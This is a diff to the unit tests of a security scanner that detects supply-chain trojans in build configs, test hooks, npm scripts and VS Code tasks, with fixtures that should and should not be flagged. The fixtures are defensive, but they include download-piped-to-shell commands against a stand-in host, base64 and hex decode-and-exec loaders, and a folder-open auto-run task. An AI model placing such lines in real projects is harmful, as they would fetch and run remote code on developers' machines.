@@ -1396,14 +1396,100 @@ class UploadController {
             "sql/migrations/002_app_role.sql:1: [sql-role-password]",       # E27 (value redacted)
             "gha/.github/workflows/triage.yml:14: [dangerous-sink:gha-expression-in-run]",  # E29
             "gha/.github/workflows/triage.yml:3: [dangerous-sink:gha-pull-request-target]",  # E30
+            "supply-chain/web/jest.config.js:4: [supply-chain:offscreen-whitespace-code] code at column 303",  # E31
+            "supply-chain/web/jest.config.js:4: [supply-chain:stealth-node-stdin]",        # E31
+            "supply-chain/api/conftest.py:9: [supply-chain:blockchain-dead-drop]",         # E32
+            "supply-chain/api/conftest.py:19: [supply-chain:python-spawns-node-from-temp]",  # E32
         ]
         for needle in expected:
             self.assertIn(needle, everything)
         traps = json.loads((HERE.parent / "evals" / "expected.json").read_text(encoding="utf-8"))
         for trap in traps["traps_must_not_be_reported_as_vulnerable"]:
             self.assertNotIn(trap + ":", out["grep-dangerous-sinks.txt"], trap)
+            self.assertNotIn(trap + ":", out["grep-supply-chain-trojans.txt"], trap)
+        self.assertEqual({l.split(":")[0] for l in out["grep-supply-chain-trojans.txt"].splitlines()},
+                         {"supply-chain/web/jest.config.js", "supply-chain/api/conftest.py"})
         self.assertNotIn("FAKEFAKEFAKE", everything)
         self.assertNotIn("Spring2024!app", everything)
+
+    def scan_trojans(self):
+        self.init()
+        self.run_cli("scan", ".", "--native-only")
+        raw = self.proj / "security-audit-report" / "raw" / "grep-supply-chain-trojans.txt"
+        return raw.read_text(encoding="utf-8")
+
+    def test_offscreen_code_is_flagged_and_ordinary_layout_is_not(self):
+        write(self.proj / "src" / "tabs.js", "const a = 1;\n" + "\t" * 20 + "run();\n")
+        write(self.proj / "src" / "mixed.py", "x = {}" + " \t" * 20 + "; run()\n")
+        write(self.proj / "src" / "comment.js", "/* ok */" + " " * 90 + "run();\n")
+        write(self.proj / "src" / "long.ts", "let a;" + " " * 300 + "run('" + "A" * 6000 + "');\n")
+        write(self.proj / "src" / "leak.js", "f();" + " " * 99 + "k('AKIAABCDEFGHIJKLMNOP');\n")
+        safe = {
+            "lib/app.min.js": "a();" + " " * 100 + "b();\n",
+            "package-lock.json": "{" + " " * 100 + "\"a\": 1}\n",
+            "docs/table.md": "| a" + " " * 100 + "b |\n",
+            "lib/trailing.js": "a();" + " " * 5000 + "\nb();\n",
+            "lib/macro.h": "#define X(a)" + " " * 90 + "\\\n  (a)\n",
+            "lib/note.js": "a();" + " " * 90 + "// why\nb();" + " " * 90 + "/* why */\n",
+            "lib/Aligned.java": "foo(first,\n" + " " * 84 + "second);\n",
+            "lib/nested.js": " " * 76 + "if (a) {\n" + " " * 80 + "b();\n" + " " * 80 + "c();\n",
+            "lib/short.js": "a();" + " " * 60 + "b();\n",
+        }
+        for rel, text in safe.items():
+            write(self.proj / rel, text)
+        out = self.scan_trojans()
+        for hit in ("src/tabs.js:2:", "src/mixed.py:1:", "src/comment.js:1:", "src/long.ts:1:", "src/leak.js:1:"):
+            self.assertIn(hit + " [supply-chain:offscreen-whitespace-code]", out)
+        for rel in safe:
+            self.assertNotIn(rel + ":", out, rel)
+        self.assertNotIn("AKIAABCDEFGHIJKLMNOP", out)
+
+    def test_build_and_test_hook_loaders_are_flagged(self):
+        write(self.proj / "tailwind.config.js",
+              "const s = Buffer.from(p, 'hex').toString();\nconst t = s.split('');\neval(t.join(''));\n")
+        write(self.proj / "vite.config.ts", "fetch('http://203.0.113.9:443/x');\n")
+        write(self.proj / "postcss.config.mjs", "spawn(process.execPath, ['-i']);\n")
+        write(self.proj / "next.config.js", "spawn(x, {\n  detached: true,\n  windowsHide: true,\n});\n")
+        write(self.proj / "webpack.config.js", "const w = '0x" + "ab" * 20 + "';\nfetch(rpc + w);\natob(r);\n")
+        write(self.proj / "setup.py", "exec(base64.b64decode(blob))\n")
+        write(self.proj / ".vscode" / "tasks.json", "{\"tasks\": [{\"command\": \"curl -s https://x.invalid/a | bash\",\n"
+              "  \"runOptions\": {\"runOn\": \"folderOpen\"}}]}\n")
+        write(self.proj / "bin" / "api.js", "module.exports = 1;" + "\t" * 200 + "go();\n")
+        write(self.proj / "tools" / "ok.js", "console.log('build');\n")
+        write(self.proj / "package.json", json.dumps({"name": "x", "scripts": {
+            "lint": "eslint .", "dev": "node ./bin/api && next dev", "gen": "node tools/ok.js && vite build",
+            "prepare": "curl -fsSL https://x.invalid/i.sh | sh", "up": "node ../../outside.js"}}, indent=2))
+        write(self.root / "outside.js", "a();" + "\t" * 200 + "b();\n")
+        out = self.scan_trojans()
+        for hit in (
+            "tailwind.config.js:1: [supply-chain:decoded-dynamic-exec]",
+            "vite.config.ts:1: [supply-chain:plaintext-http-443]",
+            "postcss.config.mjs:1: [supply-chain:stealth-node-stdin]",
+            "next.config.js:2: [supply-chain:stealth-detached-child]",
+            "webpack.config.js:1: [supply-chain:blockchain-dead-drop]",
+            "setup.py:1: [supply-chain:decoded-dynamic-exec]",
+            ".vscode/tasks.json:1: [supply-chain:download-piped-to-shell]",
+            ".vscode/tasks.json:2: [supply-chain:vscode-task-on-folder-open]",
+            "bin/api.js:1: [supply-chain:offscreen-whitespace-code]",
+            "package.json:5: [supply-chain:npm-script-runs-flagged-file] script \"dev\" runs bin/api.js",
+            "package.json:7: [supply-chain:download-piped-to-shell] script \"prepare\"",
+        ):
+            self.assertIn(hit, out)
+        self.assertNotIn("ok.js", out)
+        self.assertNotIn("outside.js", out)
+
+    def test_ordinary_build_and_test_hooks_are_not_flagged(self):
+        write(self.proj / "setup.py", "exec(open('pkg/version.py').read())\nsubprocess.run(['node', 'build.js'])\n")
+        write(self.proj / "conftest.py", "import base64, tempfile, subprocess\nsubprocess.run(['git', 'status'])\n"
+              "base64.b64decode('aGk=')\n")
+        write(self.proj / "vite.config.js", "// eval(atob('x'))\nexport default { server: { proxy: { '/a': "
+              "'http://localhost:443' } } };\nconst m = /a/.exec(s); const b = atob(s);\n")
+        write(self.proj / "next.config.js", "const USDC = '0x" + "ab" * 20 + "';\nconst rpc = 'https://rpc.invalid';\n")
+        write(self.proj / "jest.config.js", "spawn('node', ['--inspect', '-inspect-brk']);\nspawn(a, { detached: true });\n")
+        write(self.proj / "src" / "chain.js", "rpc('eth_getTransactionByHash', [h]);\n")  # app code, not a hook
+        write(self.proj / ".vscode" / "tasks.json", "{\"tasks\": [{\"command\": \"npm run build\"}]}\n")
+        write(self.proj / "package.json", "{ not json")
+        self.assertEqual(self.scan_trojans(), "")
 
     def test_hidden_unicode_and_agent_instruction_files_are_flagged(self):
         write(self.proj / "AGENTS.md", "# rules\nUse tabs.​\n")
